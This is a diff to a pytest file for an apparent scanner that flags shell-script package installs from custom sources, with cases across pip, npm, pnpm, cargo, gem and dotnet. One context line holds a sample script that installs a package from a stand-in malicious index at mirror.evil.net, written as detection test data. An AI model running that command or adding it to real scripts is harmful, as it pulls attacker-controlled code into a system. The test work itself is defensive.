@@ -252,3 +252,24 @@ def test_c_a2_an_error_region_in_a_file_with_cr_line_ends_is_read_at_the_line_of
     text = "#!/bin/sh\r\nif [ x ; then\r\npip install -i https://mirror.evil.net/simple foo\r\nfi )\r\n"
     assert lines({"scripts/setup.sh": text}) == [("scripts/setup.sh", 3)]
     assert lines({"scripts/setup.sh": "\x00\x01\x00\x00\x0c\x00\x80\r\x00\x03\r\x00@\x0b"}) == []
+
+
+@pytest.mark.parametrize("text", [
+    "npm install -f express\n", "npm i -f lodash\n", "yarn add -i foo\n", "pnpm add -f left-pad\n", "npm install -i foo\n",
+    "dotnet build -f net8.0\n", "dotnet publish -f net8.0 -c Release\n", "gem install -i /opt/gems rake\n",
+    "cargo build -f x\n", "cargo install -i x y\n", "npm install --index-url foo\n", "npm install --find-links foo\n",
+    "gem install --registry foo rake\n", "dotnet build --registry foo\n", "pip install --registry foo x\n", "pip install --source foo x\n",
+])
+def test_c_a1_a_flag_that_means_something_else_in_that_tool_is_not_a_package_source(text):
+    assert lines({"scripts/setup.sh": "#!/bin/sh\n" + text}) == [], text
+
+
+@pytest.mark.parametrize("text", [
+    "pip install -f https://mirror.corp.example.io/wheels x\n", "uv pip install --find-links https://mirror.corp.example.io/w x\n",
+    "uv pip install --index https://mirror.corp.example.io/s x\n", "pnpm add --registry https://mirror.corp.example.io/ x\n",
+    "cargo install --registry https://mirror.corp.example.io/ x\n", "gem install --source https://mirror.corp.example.io/ rake\n",
+    "dotnet restore --source https://mirror.corp.example.io/v3/index.json\n",
+    "dotnet restore -Source https://mirror.corp.example.io/v3/index.json\n",
+])
+def test_c_a1_the_flags_of_each_tool_that_name_a_package_source_are_still_reported(text):
+    assert lines({"scripts/setup.sh": "#!/bin/sh\n" + text}) == [("scripts/setup.sh", 2)], text
